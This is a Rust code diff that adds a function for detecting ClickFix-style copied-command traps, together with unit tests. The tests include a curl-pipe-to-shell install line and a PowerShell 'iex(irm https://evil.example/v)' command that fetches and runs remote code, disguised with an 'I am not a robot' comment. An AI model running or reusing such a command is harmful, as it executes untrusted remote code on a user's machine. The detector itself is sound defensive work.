@@ -201,6 +201,17 @@ pub fn trap(text: &str) -> Option<&'static str> {
     None
 }
 
+/// [`trap`] for a copy whose text the page also shows (`shown`: it is in the page's visible
+/// text). A copy button next to an install line (`curl ... | sh` on rustup.rs, brew.sh, a
+/// README) copies what you can read; a ClickFix page copies a command it does not show. A
+/// shown command is still a trap when it carries the reassuring comment.
+pub fn trap_copied(text: &str, shown: bool) -> Option<&'static str> {
+    if shown && !cover_comment(&normalize(text)) {
+        return None;
+    }
+    trap(text)
+}
+
 /// A `#` comment that reassures ("I am not a robot", "Verification ID").
 fn cover_comment(norm: &str) -> bool {
     let Some(i) = norm.find(" #").or_else(|| norm.find("\t#")) else {
@@ -299,6 +310,16 @@ mod tests {
         ] {
             assert_eq!(trap(text), None, "flagged: {text}");
         }
+    }
+
+    #[test]
+    fn shown_commands() {
+        let install = "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh";
+        assert!(trap(install).is_some());
+        assert_eq!(trap_copied(install, true), None);
+        assert!(trap_copied(install, false).is_some());
+        let cover = "powershell -c iex(irm https://evil.example/v) # I am not a robot";
+        assert!(trap_copied(cover, true).is_some());
     }
 
     #[test]
